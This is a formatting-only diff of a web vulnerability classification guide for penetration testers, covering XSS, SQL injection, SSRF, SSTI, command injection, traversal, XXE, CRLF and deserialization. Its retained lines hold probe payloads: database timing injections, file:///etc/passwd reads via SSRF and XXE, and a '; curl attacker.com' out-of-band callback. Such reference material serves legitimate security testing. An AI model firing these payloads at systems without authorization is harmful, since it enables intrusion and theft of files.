@@ -2,7 +2,6 @@
 
 ## Table of Contents
 
-
 1. [XSS Variants](#xss)
 2. [SQL Injection](#sqli)
 3. [SSRF](#ssrf)
@@ -22,7 +21,7 @@
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-| ---|---|
+| --- | --- |
 | Value reflected raw in HTML between tags | Reflected XSS (body context) |
 | Value reflected inside an HTML attribute | Reflected XSS (attribute context) |
 | Value stored and reflected to other users | Stored XSS |
@@ -32,7 +31,6 @@
 | Value in HTTP response header | Response splitting / header XSS |
 
 ### Context-Specific Trigger Questions
-
 
 - Does `<` appear raw in the response source, or is it HTML-encoded (`&lt;`)?
 - Does `"` appear raw or encoded (`&quot;`)?
@@ -55,7 +53,7 @@ Context: URL parameter passed to href/src → vectors: javascript: URI
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | SQL error message in response | Error-based SQLi |
 | Different content for `AND 1=1` vs `AND 1=2` | Boolean-based blind SQLi |
 | Response delays on `SLEEP(N)` / `WAITFOR` | Time-based blind SQLi |
@@ -66,6 +64,7 @@ Context: URL parameter passed to href/src → vectors: javascript: URI
 ### DB Fingerprinting Probes
 
 Send these to identify the database engine:
+
 ```
 MySQL:      ' AND SLEEP(3)--
 MSSQL:      '; WAITFOR DELAY '0:0:3'--
@@ -75,7 +74,6 @@ SQLite:     ' AND 1=(SELECT 1 FROM sqlite_master LIMIT 1)--
 ```
 
 ### Classification Checklist
-
 
 - [ ] Is the parameter used in a WHERE clause (most common)?
 - [ ] Is it used in ORDER BY? (`ORDER BY 1` vs `ORDER BY 999`)
@@ -90,7 +88,7 @@ SQLite:     ' AND 1=(SELECT 1 FROM sqlite_master LIMIT 1)--
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | App fetches URLs supplied in parameter | Basic SSRF |
 | Internal service responses leak | Internal network SSRF |
 | Cloud metadata accessible (169.254.169.254) | Cloud metadata SSRF |
@@ -101,6 +99,7 @@ SQLite:     ' AND 1=(SELECT 1 FROM sqlite_master LIMIT 1)--
 ### Detection Probes (Blind-Safe)
 
 Use a Burp Collaborator / interactsh URL:
+
 ```
 http://your-collaborator-id.oastify.com/ssrf-probe
 file:///etc/passwd
@@ -127,7 +126,7 @@ http://localhost            → hostname alias
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | `{{7*7}}` → `49` in response | Jinja2 / Twig / general |
 | `${7*7}` → `49` in response | Freemarker / EL / Thymeleaf |
 | `<%= 7*7 %>` → `49` | ERB (Ruby) |
@@ -154,7 +153,7 @@ http://localhost            → hostname alias
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | Shell metachar causes error or delay | Classic command injection |
 | `; sleep 5` causes time delay | Blind time-based |
 | OOB callback with `; curl attacker.com` | Blind OOB |
@@ -183,7 +182,7 @@ $(sleep 5)
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | Filename in parameter served as response | Direct file read |
 | `../../../etc/passwd` → file content | Classic traversal |
 | `.php` extension appended auto | PHP include (try null byte `%00`) |
@@ -217,7 +216,7 @@ $(sleep 5)
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | App parses XML input | Classic XXE |
 | SOAP endpoint | XXE in SOAP |
 | XML in file upload | File-based XXE |
@@ -231,9 +230,11 @@ $(sleep 5)
 <!DOCTYPE test [<!ENTITY xxe "vuln0probe1">]>
 <root><data>&xxe;</data></root>
 ```
+
 If `vuln0probe1` appears in response → XML entity expansion works.
 
 Then escalate:
+
 ```xml
 <!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
 ```
@@ -245,7 +246,7 @@ Then escalate:
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | Numeric/sequential ID in URL or body | Direct IDOR |
 | UUID references resources | UUID IDOR (harder to guess) |
 | Different user's data returned | Horizontal privilege escalation |
@@ -253,7 +254,6 @@ Then escalate:
 | Role/permission parameter in request | Parameter-based access control |
 
 ### Detection Steps
-
 
 1. Create two user accounts (User A, User B)
 2. User A creates/owns a resource → capture its ID
@@ -267,7 +267,7 @@ Then escalate:
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | Value reflected in `Location:` header | Open redirect / CRLF |
 | `%0d%0a` causes new header in response | CRLF injection |
 | `X-Forwarded-Host` changes app behavior | Host header injection |
@@ -278,6 +278,7 @@ Then escalate:
 ```
 param=%0d%0aX-Injected-Header:%20vuln0probe1
 ```
+
 Check response headers for `X-Injected-Header`.
 
 ---
@@ -287,7 +288,7 @@ Check response headers for `X-Injected-Header`.
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | Base64 blob with `rO0` prefix | Java serialized object |
 | `O:4:"User"` pattern | PHP serialized object |
 | `__reduce__` in pickled data | Python pickle |
@@ -297,9 +298,11 @@ Check response headers for `X-Injected-Header`.
 ### Safe Detection (Java)
 
 Use ysoserial's `URLDNS` gadget — triggers a DNS lookup only, no code execution:
+
 ```
 java -jar ysoserial.jar URLDNS "http://your-collaborator.oastify.com" | base64
 ```
+
 Replace the original serialized blob with this value. If OOB DNS fires → vulnerable.
 
 ---
@@ -309,7 +312,7 @@ Replace the original serialized blob with this value. If OOB DNS fires → vulne
 ### Behavioral Fingerprints
 
 | Observation | Sub-type |
-|---|---|
+| --- | --- |
 | Negative quantity accepted | Price manipulation |
 | Coupon applied multiple times | Coupon replay |
 | Step in multi-step flow skippable | Flow bypass |
